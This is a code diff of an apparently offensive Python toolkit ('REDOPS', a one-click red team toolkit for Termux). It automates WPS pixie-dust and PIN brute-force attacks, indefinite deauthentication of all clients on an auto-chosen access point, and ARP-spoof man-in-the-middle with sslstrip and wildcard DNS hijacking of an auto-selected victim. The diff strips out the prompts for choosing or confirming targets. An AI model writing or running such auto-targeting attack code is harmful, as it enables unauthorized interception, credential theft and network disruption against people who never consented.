@@ -23,6 +23,7 @@ from . import installer
 from . import report as report_mod
 from . import runner
 from . import sysinfo
+from . import ui
 from .attacks import bluetooth, jammer, mitm, recon, wps
 from .config import Config
 from .runner import CANCEL, active_count, kill_active_processes
@@ -96,6 +97,26 @@ def _ask_yn(prompt: str, default: bool = False) -> bool:
 
 def _is_ip(value: str) -> bool:
     return bool(IP_RE.match(value))
+
+
+def _norm_channel(val):
+    """Normalise a scan 'channel' field to a 1-14 integer when possible.
+
+    termux-wifi-scaninfo may report a frequency in MHz (2412, 5180, ...).
+    2.4 GHz MHz values map cleanly; anything else returns None (caller
+    falls back to the last-resort prompt).
+    """
+    try:
+        v = int(float(val))
+    except (TypeError, ValueError):
+        return None
+    if 1 <= v <= 14:
+        return v
+    if 2400 <= v < 2500:
+        ch = round((v - 2407) / 5)
+        if 1 <= ch <= 14:
+            return ch
+    return None
 
 
 # ---------------------------------------------------------------------------
@@ -250,125 +271,127 @@ class App:
             self.in_operation = False
 
     def pick_interface(self):
+        """Auto-select a wireless interface; only ask when none detected."""
         ifaces = self.caps.get("interfaces") or []
-        if len(ifaces) == 1:
-            self.session.event(f"iface: auto-selected {ifaces[0]}")
-            return ifaces[0]
-        if ifaces:
-            print("  wireless interfaces:")
-            for i, name in enumerate(ifaces, 1):
-                print(f"    {i}) {name}")
-            idx = _ask_int("  choose interface [1]: ", default=1,
-                           lo=1, hi=len(ifaces))
-            return ifaces[idx - 1]
-        print("  [!] no wireless interface detected "
-              "(root required for monitor mode)")
-        return _ask("  interface name [wlan0]: ", default="wlan0")
+        if not ifaces:
+            print(ui.warn("  no wireless interface detected "
+                          "(root required for monitor mode)"))
+            return _ask("  interface name [wlan0]: ", default="wlan0")
+        # fully automatic: prefer a classic wifi name, else the first entry
+        chosen = next((n for n in ifaces
+                       if re.match(r"^(wlan|wl|ath|mlan)", n)), ifaces[0])
+        self.session.event(f"iface: auto-selected {chosen}")
+        return chosen
+
+    @staticmethod
+    def _best_ap(candidates):
+        """Auto-pick: WPS-capable first, then strongest signal (no input)."""
+        def key(a):
+            wps_flag = 1 if a.get("wps") else 0
+            try:
+                rssi = int(float(a.get("rssi", -100)))
+            except (TypeError, ValueError):
+                rssi = -100
+            return (wps_flag, rssi)
+        return max(candidates, key=key)
 
     def pick_target_ap(self, need_wps: bool = True):
-        """Pick a target AP from the cached scan, or enter one manually."""
-        aps = self.config.load_scan().get("wifi", [])
-        candidates = [a for a in aps
-                      if (a.get("wps") or not need_wps)]
-        if candidates:
-            print("  cached scan targets:")
-            for i, ap in enumerate(candidates, 1):
-                flag = "WPS" if ap.get("wps") else "---"
-                print(f"    {i}) {str(ap.get('ssid', '?')):<24} "
-                      f"{ap.get('bssid', '?')} ch{ap.get('channel', '?')} {flag}")
-            idx = _ask_int("  choose target [1]: ", default=1,
-                           lo=1, hi=len(candidates))
-            ap = candidates[idx - 1]
-            bssid = ap.get("bssid")
-            try:
-                channel = int(ap.get("channel"))
-            except (TypeError, ValueError):
-                channel = None
-            if channel is None:
-                channel = _ask_int("  channel [1]: ", default=1, lo=1, hi=14)
-            return bssid, channel
+        """One-click AP target: cached scan -> auto scan -> best candidate.
 
-        print("  no cached scan target - enter details manually")
+        The user never types a BSSID unless every automated source fails.
+        """
+        aps = self.config.load_scan().get("wifi", [])
+        candidates = [a for a in aps if (a.get("wps") or not need_wps)]
+        if not candidates:
+            print(ui.info("  no cached AP - auto scanning ..."))
+            aps = recon.wifi_scan(self)
+            candidates = [a for a in aps if (a.get("wps") or not need_wps)]
+        if candidates:
+            ap = self._best_ap(candidates)
+            bssid = ap.get("bssid")
+            if bssid and bssid != "?":
+                channel = _norm_channel(ap.get("channel"))
+                self.session.event(
+                    f"target: auto-selected {ap.get('ssid', '?')} {bssid} "
+                    f"ch{channel or '?'}")
+                if channel:
+                    return bssid, channel
+                # 5 GHz / unknown channel: last-resort numeric prompt only
+                channel = _ask_int("  channel [1]: ", default=1, lo=1, hi=14)
+                return bssid, channel
+        # true last resort
+        print(ui.warn("  no usable AP found - enter details manually"))
         bssid = _ask("  target BSSID (AA:BB:CC:DD:EE:FF): ",
                      validator=lambda v: bool(BSSID_RE.match(v)))
         channel = _ask_int("  channel [1]: ", default=1, lo=1, hi=14)
         return bssid, channel
 
-    # -- wizards ----------------------------------------------------------------
+    # -- wizards (one-click: everything that can be automated IS automated) --
     def wizard_recon(self):
-        print("\n  Recon modes:")
-        print("    1) wifi scan        2) network scan")
-        print("    3) bluetooth scan   4) all of the above")
-        choice = _ask("  choose [1]: ", default="1")
-        if choice in ("1", "4"):
-            recon.wifi_scan(self)
-        if choice in ("2", "4"):
-            recon.network_scan(self)
-        if choice in ("3", "4"):
-            bluetooth.scan(self)
+        """Run every scan this device can run - no mode question."""
+        recon.wifi_scan(self)
+        recon.network_scan(self)
+        bluetooth.scan(self)
 
     def wizard_wps(self):
-        print("\n  WPS attacks:")
-        print("    1) Pixie dust            (offline PIN recovery)")
-        print("    2) WPS PIN brute force   (reaver / bully)")
-        choice = _ask("  choose [1]: ", default="1")
+        """One-click WPS: pixie dust first, auto fallback to PIN brute force."""
         iface = self.pick_interface()
         bssid, channel = self.pick_target_ap(need_wps=True)
         if not bssid:
             return
-        if choice == "1":
-            default_secs = int(self.config.get("attack", "pixie_capture_seconds", 60))
-            seconds = _ask_int("  capture seconds [60]: ", default=default_secs,
-                               lo=5, hi=3600)
-            wps.pixie_dust(self, bssid, channel, iface, seconds)
-        else:
-            engine = _ask("  engine (auto/reaver/bully) [auto]: ", default="auto")
-            minutes = _ask_int("  max minutes (0 = until stopped) [0]: ",
-                               default=0, lo=0, hi=720)
+        seconds = int(self.config.get("attack", "pixie_capture_seconds", 60))
+        pin = wps.pixie_dust(self, bssid, channel, iface, seconds)
+        if pin:
+            return
+        # automatic fallback chain: online PIN brute force, no questions
+        if shutil.which("reaver") or shutil.which("bully"):
+            minutes = int(self.config.get("attack", "wps_pin_minutes", 5))
+            self.session.event(
+                f"pixie dust did not recover the PIN - auto falling back to "
+                f"online brute force ({minutes} min budget)")
             wps.wps_pin(self, bssid, channel, iface,
-                        engine=engine, timeout=minutes * 60)
+                        engine="auto", timeout=minutes * 60)
+        else:
+            self.session.event("wps: pixie failed and no brute force engine "
+                               "installed (try 'bash install.sh --full')",
+                               "WARN")
 
     def wizard_jam(self):
+        """One-click jammer: beacon flood if possible, then deauth all."""
         iface = self.pick_interface()
         bssid, _channel = self.pick_target_ap(need_wps=False)
         if not bssid:
             return
-        client = _ask("  victim MAC (blank = kick ALL clients): ", default="") \
-            or None
-        duration = _ask_int("  duration seconds (0 = until stopped) [0]: ",
-                            default=0, lo=0, hi=86400)
-        ok = jammer.deauth(self, bssid, iface, client=client, duration=duration)
-        if ok and _ask_yn("  also run beacon flood (mdk3)? ", False):
-            ssid = _ask("  fake SSID (blank = default): ", default="") or None
-            jammer.beacon_flood(self, iface, ssid)
+        jammer.beacon_flood(self, iface)   # auto-skips when mdk3 is absent
+        jammer.deauth(self, bssid, iface, client=None, duration=0)
 
     def wizard_mitm(self):
-        gw, _my_ip = recon.default_gateway()
+        """One-click MITM: auto gateway, auto victim, full DNS hijack."""
+        gw, my_ip = recon.default_gateway()
         iface = self.pick_interface()
-        gateway = _ask(f"  gateway IP [{gw or '192.168.1.1'}]: ",
-                       default=gw or "192.168.1.1", validator=_is_ip)
-        target = _ask("  victim IP: ", validator=_is_ip)
-        sslstrip = _ask_yn("  enable sslstrip (HTTPS downgrade)? ",
-                           bool(self.caps.get("root")))
-        dns_raw = _ask("  DNS spoof rules (example.com=10.0.0.99, blank=skip): ",
-                       default="")
-        dns_rules = {}
-        for pair in (dns_raw or "").split(","):
-            if "=" in pair:
-                dom, ip = pair.split("=", 1)
-                dom, ip = dom.strip().lower().lstrip("."), ip.strip()
-                if dom and ip:
-                    dns_rules[dom] = ip
-        duration = _ask_int("  duration seconds (0 = until stopped) [0]: ",
-                            default=0, lo=0, hi=86400)
-        mitm.run_mitm(self, target, gateway, iface,
-                      sslstrip=sslstrip, duration=duration,
-                      dns_rules=dns_rules or None)
+        gateway = gw or "192.168.1.1"
+        self.session.event(f"mitm: gateway auto-detected: {gateway}")
+
+        # victim: first live host from the kernel neighbour table (no typing)
+        hosts = recon.live_hosts(exclude={gw, my_ip})
+        target = None
+        if hosts:
+            print("  live hosts (auto-picking the first):")
+            for i, h in enumerate(hosts[:5], 1):
+                print(f"    {i}) {h['ip']} {h.get('mac', '')}")
+            target = hosts[0]["ip"]
+        if not target:
+            target = _ask("  victim IP (last resort): ", validator=_is_ip)
+        self.session.event(f"mitm: victim auto-selected: {target}")
+
+        sslstrip = bool(self.caps.get("root"))
+        dns_rules = {"*": my_ip} if my_ip else None
+        mitm.run_mitm(self, target, gateway, iface, sslstrip=sslstrip,
+                      duration=0, dns_rules=dns_rules)
 
     def wizard_bluetooth(self):
         devices = bluetooth.scan(self)
         if not devices:
-            _ask("  no devices found - Enter to go back: ", default="")
             return
         print("  discovered devices:")
         for i, dev in enumerate(devices, 1):
@@ -437,24 +460,33 @@ class App:
 
     # -- menu -------------------------------------------------------------------
     def _print_menu(self):
-        print(BANNER)
-        print(f"  REDOPS v{__version__} - one-click red team toolkit (Termux)")
-        print("=" * 62)
-        print("  " + sysinfo.summary_line(self.caps))
+        print(ui.paint(BANNER, ui.CYAN, ui.BOLD))
+        print(ui.bold(
+            f"  REDOPS v{__version__} - one-click red team toolkit (Termux)"))
+        print(ui.dim("=" * 62))
+        print("  " + ui.yellow(sysinfo.summary_line(self.caps)))
         if self.session:
-            print(f"  session: {self.session.path}")
-        print("=" * 62)
-        print("  1) Recon & scan         wifi / network / bluetooth")
-        print("  2) WPS attack           pixie dust / PIN brute force")
-        print("  3) Jammer / deauth      kick clients off a target AP")
-        print("  4) Hijack / MITM        ARP spoof + sslstrip")
-        print("  5) Bluetooth attack     fingerprint / spoof / probe / flood")
-        print("  6) Ollama assistant     local LLM copilot")
-        print("  7) Session report       view + LLM summary")
-        print("  8) Re-run capability scan")
-        print("  9) Setup / install tools")
-        print("  0) Exit (graceful shutdown)")
-        print("=" * 62)
+            print(ui.dim(f"  session: {self.session.path}"))
+        print(ui.dim("=" * 62))
+        opts = [
+            ("1", "Recon & scan", "wifi / network / bluetooth", "cyan"),
+            ("2", "WPS attack", "pixie dust / PIN brute force", "red"),
+            ("3", "Jammer / deauth", "kick clients off a target AP", "red"),
+            ("4", "Hijack / MITM", "ARP spoof + sslstrip + DNS hijack", "red"),
+            ("5", "Bluetooth attack", "fingerprint / spoof / probe / flood", "red"),
+            ("6", "Ollama assistant", "local LLM copilot", "magenta"),
+            ("7", "Session report", "view + LLM summary", "blue"),
+            ("8", "Re-run capability scan", "", "blue"),
+            ("9", "Setup / install tools", "", "green"),
+            ("0", "Exit", "graceful shutdown", "yellow"),
+        ]
+        for num, title, desc, color in opts:
+            line = f"  {ui.paint(num, getattr(ui, color))}) " \
+                   f"{ui.bold(title)}"
+            if desc:
+                line += ui.dim(f"  {desc}")
+            print(line)
+        print(ui.dim("=" * 62))
 
     def menu(self):
         handlers = {
